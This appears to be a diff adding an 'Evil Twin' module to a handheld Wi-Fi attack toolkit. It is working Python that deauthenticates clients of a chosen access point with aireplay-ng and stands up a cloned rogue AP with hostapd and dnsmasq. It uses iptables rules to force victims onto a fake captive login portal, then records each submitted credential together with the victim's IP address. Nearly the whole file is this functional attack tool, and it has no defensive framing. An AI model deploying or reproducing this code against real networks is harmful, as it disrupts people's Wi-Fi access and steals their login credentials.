@@ -1,0 +1,529 @@
+"""
+Evil Twin — clone an AP, deauth its clients, and serve a captive portal.
+
+Flow:
+  SCAN  → user selects target AP from wifi_scan() results
+  ATTACK → (1) iface1 monitor mode + aireplay-ng continuous deauth
+            (2) iface2 managed mode + hostapd (cloned SSID) + dnsmasq (DHCP)
+            (3) iptables redirect port 80/53 to captive portal HTTP server
+  CREDS → scrollable table of captured credentials
+
+All subprocess calls via ctx.hal.sys_exec(argv[]) — no shell=True.
+Config files written from templates in assets/, never as inline strings.
+"""
+from __future__ import annotations
+
+import http.server
+import json
+import threading
+import urllib.parse
+from datetime import datetime, timezone
+from pathlib import Path
+from typing import Any
+
+from PIL import Image
+
+from flint.core.dependency import Dependency
+from flint.core.tool import flint_tool
+from flint.display.config import ScaledDraw
+from flint.display.theme import (
+    VOID,
+    BG_SECONDARY,
+    STONE_700,
+    STONE_800,
+    BG_ELEVATED,
+    TEXT_PRIMARY,
+    TEXT_MUTED,
+    CYAN_500,
+    SUCCESS,
+    WARNING,
+    ERROR,
+    INFO,
+    load_font,
+)
+from flint.ui.key_hints import render_key_hints, HINT_H
+
+_ASSETS = Path(__file__).parent / "assets"
+_HOSTAPD_TPL = (_ASSETS / "hostapd_evil_twin.conf.tpl").read_text()
+_DNSMASQ_TPL = (_ASSETS / "dnsmasq_evil_twin.conf.tpl").read_text()
+
+_GATEWAY_IP = "10.0.66.1"
+_PORTAL_PORT = 80
+_HOSTAPD_CONF = "/tmp/flint_evil_twin_hostapd.conf"
+_DNSMASQ_CONF = "/tmp/flint_evil_twin_dnsmasq.conf"
+
+_HEADER_H = 18
+_PAD_X = 4
+_PAD_Y = 2
+_ROW_H = 14
+
+_SUCCESS_HTML = (
+    "<!DOCTYPE html><html><head><meta charset=UTF-8><title>Connected</title></head>"
+    "<body><h2>Connected!</h2><p>You are now online.</p></body></html>"
+)
+_PORTAL_HTML = (_ASSETS / "wifi_login.html").read_text(encoding="utf-8")
+
+
+class _PortalHandler(http.server.BaseHTTPRequestHandler):
+    capture_cb: Any = None
+
+    def log_message(self, fmt: str, *args: object) -> None:
+        pass
+
+    def _send_html(self, body: str, code: int = 200) -> None:
+        enc = body.encode()
+        self.send_response(code)
+        self.send_header("Content-Type", "text/html; charset=utf-8")
+        self.send_header("Content-Length", str(len(enc)))
+        self.end_headers()
+        self.wfile.write(enc)
+
+    def do_GET(self) -> None:  # noqa: N802
+        captive = {
+            "/generate_204", "/gen_204", "/hotspot-detect.html",
+            "/ncsi.txt", "/connecttest.txt",
+        }
+        if self.path in captive:
+            self.send_response(302)
+            self.send_header("Location", f"http://{_GATEWAY_IP}/")
+            self.end_headers()
+            return
+        self._send_html(_PORTAL_HTML)
+
+    def do_POST(self) -> None:  # noqa: N802
+        length = int(self.headers.get("Content-Length", 0))
+        body = self.rfile.read(length).decode(errors="replace")
+        fields = dict(urllib.parse.parse_qsl(body))
+        cb = self.__class__.capture_cb
+        if cb is not None:
+            cb(self.client_address[0], fields)
+        self._send_html(_SUCCESS_HTML)
+
+
+@flint_tool
+class EvilTwinTool:
+    id = "evil_twin"
+    name = "Evil Twin"
+    category = "WiFi"
+    icon = ""  # fa-clone
+    dependencies = [
+        Dependency(name="hostapd", required=True),
+        Dependency(name="dnsmasq", required=True),
+        Dependency(name="aireplay-ng", required=True),
+    ]
+
+    def __init__(self) -> None:
+        self._state = "SCAN"          # SCAN | ATTACK | CREDS
+        self._ap_list: list[dict] = []
+        self._scroll = 0
+        self._running = False
+        self._error: str | None = None
+        self._status_msg = "Press KEY1 to scan"
+        self._credentials: list[dict] = []
+        self._creds_scroll = 0
+        self._target: dict | None = None
+        self._deauth_iface: str | None = None
+        self._ap_iface: str | None = None
+        self._http_server: http.server.HTTPServer | None = None
+        self._ctx: Any = None
+        self._lock = threading.Lock()
+        # worker stop event for deauth thread
+        self._stop_event = threading.Event()
+
+    # ------------------------------------------------------------------
+    # Tool contract
+    # ------------------------------------------------------------------
+
+    def init(self, ctx: Any) -> None:
+        self._ctx = ctx
+        self._state = "SCAN"
+        self._ap_list = []
+        self._scroll = 0
+        self._running = False
+        self._error = None
+        self._status_msg = "Press KEY1 to scan"
+        self._credentials = []
+        self._creds_scroll = 0
+        self._target = None
+        self._stop_event.clear()
+
+    def deinit(self, ctx: Any) -> None:
+        self._stop_attack()
+
+    def render(self, draw: ScaledDraw, img: Image.Image) -> None:
+        draw.rectangle([(0, 0), (img.width, img.height)], fill=VOID)
+        if self._state == "SCAN":
+            self._render_scan(draw, img)
+        elif self._state == "ATTACK":
+            self._render_attack(draw, img)
+        else:
+            self._render_creds(draw, img)
+
+    def on_key(self, ctx: Any, key: str) -> None:
+        if self._state == "SCAN":
+            self._on_key_scan(ctx, key)
+        elif self._state == "ATTACK":
+            self._on_key_attack(ctx, key)
+        else:
+            self._on_key_creds(ctx, key)
+
+    # ------------------------------------------------------------------
+    # Key handlers
+    # ------------------------------------------------------------------
+
+    def _on_key_scan(self, ctx: Any, key: str) -> None:
+        if key == "KEY1":
+            threading.Thread(target=self._do_scan, daemon=True).start()
+        elif key == "UP":
+            self._scroll = max(0, self._scroll - 1)
+        elif key == "DOWN":
+            max_scroll = max(0, len(self._ap_list) - 1)
+            self._scroll = min(max_scroll, self._scroll + 1)
+        elif key == "OK":
+            if self._ap_list:
+                self._target = self._ap_list[self._scroll]
+                self._state = "ATTACK"
+                self._running = True
+                self._credentials = []
+                self._stop_event.clear()
+                threading.Thread(target=self._attack_worker, daemon=True).start()
+
+    def _on_key_attack(self, ctx: Any, key: str) -> None:
+        if key == "OK":
+            self._stop_attack()
+        elif key == "RIGHT":
+            self._state = "CREDS"
+            self._creds_scroll = 0
+        elif key == "BACK":
+            self._stop_attack()
+            self._state = "SCAN"
+
+    def _on_key_creds(self, ctx: Any, key: str) -> None:
+        if key == "LEFT":
+            self._state = "ATTACK"
+        elif key == "UP":
+            self._creds_scroll = max(0, self._creds_scroll - 1)
+        elif key == "DOWN":
+            with self._lock:
+                max_offset = max(0, len(self._credentials) - 1)
+            self._creds_scroll = min(max_offset, self._creds_scroll + 1)
+
+    # ------------------------------------------------------------------
+    # Rendering
+    # ------------------------------------------------------------------
+
+    def _render_header(self, draw: ScaledDraw, img: Image.Image, title: str) -> None:
+        font = load_font("xs")
+        draw.rectangle([(0, 0), (img.width, _HEADER_H)], fill=BG_SECONDARY)
+        draw.line([(0, _HEADER_H), (img.width, _HEADER_H)], fill=STONE_700)
+        draw.text((_PAD_X, 4), title, fill=CYAN_500, font=font)
+
+    def _render_scan(self, draw: ScaledDraw, img: Image.Image) -> None:
+        font = load_font("xs")
+        self._render_header(draw, img, "EVIL TWIN — SCAN")
+
+        y = _HEADER_H + _PAD_Y + 2
+        msg_color = WARNING if "Scanning" in self._status_msg else TEXT_MUTED
+        draw.text((_PAD_X, y), self._status_msg[:44], fill=msg_color, font=font)
+        y += _ROW_H
+
+        if self._error:
+            draw.text((_PAD_X, y), f"ERR: {self._error[:40]}", fill=ERROR, font=font)
+            render_key_hints(draw, img, [("KEY1", "Retry"), ("BACK", "Exit")])
+            return
+
+        content_bottom = img.height - HINT_H - _PAD_Y
+        max_rows = max(1, (content_bottom - y) // _ROW_H)
+        visible = self._ap_list[self._scroll: self._scroll + max_rows]
+
+        for i, ap in enumerate(visible):
+            ry = y + i * _ROW_H
+            bg = STONE_800 if i % 2 == 0 else BG_ELEVATED
+            draw.rectangle([(0, ry), (img.width, ry + _ROW_H - 1)], fill=bg)
+            ssid_txt = ap["ssid"][:18] if ap.get("ssid") else "<hidden>"
+            rssi = ap.get("rssi", ap.get("signal", "?"))
+            ch = ap.get("channel", "?")
+            label = f"{ssid_txt:<18} {rssi:>4} ch{ch}"
+            fg = CYAN_500 if i == 0 else TEXT_PRIMARY
+            draw.text((_PAD_X, ry + 2), label, fill=fg, font=font)
+
+        if not self._ap_list:
+            draw.text((_PAD_X, y + 8), "No APs. Press KEY1 to scan.", fill=TEXT_MUTED, font=font)
+
+        render_key_hints(draw, img, [("OK", "Select"), ("↑↓", "Move"), ("KEY1", "Scan"), ("BACK", "Exit")])
+
+    def _render_attack(self, draw: ScaledDraw, img: Image.Image) -> None:
+        font = load_font("xs")
+        self._render_header(draw, img, "EVIL TWIN — ATTACK")
+
+        y = _HEADER_H + _PAD_Y + 4
+
+        with self._lock:
+            msg = self._status_msg
+            cred_count = len(self._credentials)
+            running = self._running
+
+        target_ssid = self._target["ssid"] if self._target else "—"
+        status_color = SUCCESS if running else ERROR
+        status_txt = "RUNNING" if running else "STOPPED"
+
+        draw.text((_PAD_X, y), f"Status: {status_txt}", fill=status_color, font=font)
+        y += _ROW_H
+        draw.text((_PAD_X, y), f"Target: {target_ssid[:28]}", fill=TEXT_PRIMARY, font=font)
+        y += _ROW_H
+        draw.text((_PAD_X, y), msg[:44], fill=TEXT_MUTED, font=font)
+        y += _ROW_H + 4
+
+        draw.line([(0, y), (img.width, y)], fill=STONE_700)
+        y += 4
+
+        cred_color = WARNING if cred_count else TEXT_MUTED
+        draw.text((_PAD_X, y), f"Creds captured: {cred_count}", fill=cred_color, font=font)
+        y += _ROW_H
+
+        with self._lock:
+            last = self._credentials[-1] if self._credentials else None
+
+        if last:
+            first_field = next(iter(last["fields"].items()), ("?", "?"))
+            draw.text((_PAD_X, y), f"Last: {str(first_field[1])[:28]}", fill=INFO, font=font)
+
+        if self._error:
+            draw.text((_PAD_X, img.height - HINT_H - _ROW_H - 2),
+                      f"ERR: {self._error[:40]}", fill=ERROR, font=font)
+
+        action = "Stop" if running else "Back"
+        render_key_hints(draw, img, [("OK", action), ("→", "Creds"), ("BACK", "Stop")])
+
+    def _render_creds(self, draw: ScaledDraw, img: Image.Image) -> None:
+        font = load_font("xs")
+        self._render_header(draw, img, "EVIL TWIN — CREDS")
+
+        content_top = _HEADER_H
+        content_bottom = img.height - HINT_H
+
+        # Table header row
+        draw.rectangle([(0, content_top), (img.width, content_top + _ROW_H)], fill=STONE_800)
+        draw.text((_PAD_X, content_top + 2), "IP", fill=TEXT_MUTED, font=font)
+        draw.text((80, content_top + 2), "FIELD", fill=TEXT_MUTED, font=font)
+        draw.text((160, content_top + 2), "VALUE", fill=TEXT_MUTED, font=font)
+        content_top += _ROW_H
+
+        with self._lock:
+            creds = list(self._credentials)
+
+        rows: list[tuple[str, str, str]] = []
+        for entry in creds:
+            ip = entry["ip"]
+            for k, v in entry["fields"].items():
+                rows.append((ip, k[:10], str(v)[:18]))
+
+        max_rows = max(1, (content_bottom - content_top) // _ROW_H)
+        visible = rows[self._creds_scroll: self._creds_scroll + max_rows]
+
+        for i, (ip, field, val) in enumerate(visible):
+            ry = content_top + i * _ROW_H
+            bg = STONE_800 if i % 2 == 0 else BG_ELEVATED
+            draw.rectangle([(0, ry), (img.width - 3, ry + _ROW_H - 1)], fill=bg)
+            draw.text((_PAD_X, ry + 2), ip, fill=TEXT_PRIMARY, font=font)
+            draw.text((80, ry + 2), field, fill=TEXT_PRIMARY, font=font)
+            draw.text((160, ry + 2), val, fill=WARNING, font=font)
+
+        if not rows:
+            draw.text((_PAD_X, content_top + 8), "No credentials yet.", fill=TEXT_MUTED, font=font)
+
+        render_key_hints(draw, img, [("←", "Back"), ("↑↓", "Scroll")])
+
+    # ------------------------------------------------------------------
+    # Scan worker
+    # ------------------------------------------------------------------
+
+    def _do_scan(self) -> None:
+        with self._lock:
+            self._status_msg = "Scanning..."
+            self._error = None
+        try:
+            aps = self._ctx.hal.wifi_scan()
+            with self._lock:
+                self._ap_list = aps
+                self._scroll = 0
+                self._status_msg = f"Found {len(aps)} APs"
+        except Exception as exc:
+            with self._lock:
+                self._error = str(exc)
+                self._status_msg = "Scan failed"
+
+    # ------------------------------------------------------------------
+    # Attack worker
+    # ------------------------------------------------------------------
+
+    def _attack_worker(self) -> None:
+        try:
+            self._setup_attack()
+            self._serve_portal()
+        except Exception as exc:
+            with self._lock:
+                self._error = str(exc)
+                self._running = False
+                self._status_msg = "Attack failed"
+        finally:
+            self._running = False
+
+    def _setup_attack(self) -> None:
+        hal = self._ctx.hal
+        target = self._target
+        if target is None:
+            raise RuntimeError("No target selected")
+
+        ssid = target["ssid"]
+        channel = str(target.get("channel", 6) or 6)
+        bssid = target.get("bssid", "")
+
+        ifaces = hal.sys_net_interfaces()
+        # Use first two interfaces: iface[0] for deauth (monitor), iface[1] for AP
+        if len(ifaces) < 2:
+            raise RuntimeError(f"Need 2 WiFi interfaces, found {len(ifaces)}: {ifaces}")
+
+        self._deauth_iface = ifaces[0]
+        self._ap_iface = ifaces[1]
+
+        with self._lock:
+            self._status_msg = "Enabling monitor mode..."
+
+        hal.wifi_monitor_mode(self._deauth_iface)
+
+        # Start continuous deauth in background thread
+        threading.Thread(
+            target=self._deauth_loop,
+            args=(self._deauth_iface, bssid, channel),
+            daemon=True,
+        ).start()
+
+        with self._lock:
+            self._status_msg = "Configuring rogue AP..."
+
+        # Write hostapd config
+        hostapd_conf = _HOSTAPD_TPL.format(iface=self._ap_iface, ssid=ssid, channel=channel)
+        with open(_HOSTAPD_CONF, "w") as fh:
+            fh.write(hostapd_conf)
+
+        # Write dnsmasq config
+        dnsmasq_conf = _DNSMASQ_TPL.format(iface=self._ap_iface)
+        with open(_DNSMASQ_CONF, "w") as fh:
+            fh.write(dnsmasq_conf)
+
+        hal.sys_exec(["ip", "link", "set", self._ap_iface, "up"])
+        hal.sys_exec(["ip", "addr", "flush", "dev", self._ap_iface])
+        hal.sys_exec(["ip", "addr", "add", f"{_GATEWAY_IP}/24", "dev", self._ap_iface])
+
+        # Kill stale instances
+        hal.sys_exec(["pkill", "-f", "hostapd"])
+        hal.sys_exec(["pkill", "-f", "dnsmasq"])
+
+        with self._lock:
+            self._status_msg = "Starting hostapd..."
+
+        code, out = hal.sys_exec(["hostapd", "-B", _HOSTAPD_CONF])
+        if code != 0:
+            raise RuntimeError(f"hostapd: {out[:80]}")
+
+        code, out = hal.sys_exec([
+            "dnsmasq",
+            f"--conf-file={_DNSMASQ_CONF}",
+            "--pid-file=/tmp/flint_evil_twin_dnsmasq.pid",
+        ])
+        if code != 0:
+            raise RuntimeError(f"dnsmasq: {out[:80]}")
+
+        # iptables redirect
+        hal.sys_exec(["iptables", "-t", "nat", "-F"])
+        hal.sys_exec([
+            "iptables", "-t", "nat", "-A", "PREROUTING",
+            "-i", self._ap_iface, "-p", "tcp", "--dport", "80",
+            "-j", "DNAT", "--to-destination", f"{_GATEWAY_IP}:{_PORTAL_PORT}",
+        ])
+        hal.sys_exec([
+            "iptables", "-t", "nat", "-A", "PREROUTING",
+            "-i", self._ap_iface, "-p", "udp", "--dport", "53",
+            "-j", "DNAT", "--to-destination", f"{_GATEWAY_IP}:53",
+        ])
+        hal.sys_exec(["iptables", "-t", "nat", "-A", "POSTROUTING", "-j", "MASQUERADE"])
+
+        with self._lock:
+            self._status_msg = f"AP '{ssid}' live"
+
+    def _deauth_loop(self, iface: str, bssid: str, channel: str) -> None:
+        hal = self._ctx.hal
+        while not self._stop_event.is_set() and self._running:
+            argv = ["aireplay-ng", "--deauth", "5", "-a", bssid, iface]
+            hal.sys_exec(argv)
+
+    def _serve_portal(self) -> None:
+        capture_cb = self._capture_credential
+
+        class _Handler(_PortalHandler):
+            pass
+
+        _Handler.capture_cb = capture_cb
+
+        try:
+            self._http_server = http.server.HTTPServer(("0.0.0.0", _PORTAL_PORT), _Handler)
+        except OSError:
+            self._http_server = http.server.HTTPServer(("0.0.0.0", 8080), _Handler)
+
+        self._http_server.timeout = 0.5
+        while self._running and not self._stop_event.is_set():
+            self._http_server.handle_request()
+
+    def _capture_credential(self, ip: str, fields: dict) -> None:
+        entry = {
+            "timestamp": datetime.now(timezone.utc).isoformat(),
+            "ip": ip,
+            "fields": fields,
+        }
+        with self._lock:
+            self._credentials.append(entry)
+        if self._ctx is not None:
+            key = f"cred_{len(self._credentials)}"
+            self._ctx.hal.storage_set(self._ctx, self.id, key, json.dumps(entry))
+
+    # ------------------------------------------------------------------
+    # Cleanup
+    # ------------------------------------------------------------------
+
+    def _stop_attack(self) -> None:
+        self._running = False
+        self._stop_event.set()
+
+        if self._http_server is not None:
+            try:
+                self._http_server.server_close()
+            except Exception:
+                pass
+            self._http_server = None
+
+        if self._ctx is None:
+            return
+
+        hal = self._ctx.hal
+        hal.sys_exec(["pkill", "-f", "hostapd"])
+        hal.sys_exec(["pkill", "-f", "dnsmasq"])
+        hal.sys_exec(["iptables", "-t", "nat", "-F"])
+
+        if self._deauth_iface:
+            try:
+                hal.wifi_disable_monitor_mode(self._deauth_iface)
+            except Exception:
+                pass
+
+        if self._ap_iface:
+            hal.sys_exec(["ip", "addr", "flush", "dev", self._ap_iface])
+
+        for path in (_HOSTAPD_CONF, _DNSMASQ_CONF):
+            try:
+                Path(path).unlink(missing_ok=True)
+            except Exception:
+                pass
+
+        with self._lock:
+            self._status_msg = "Stopped"
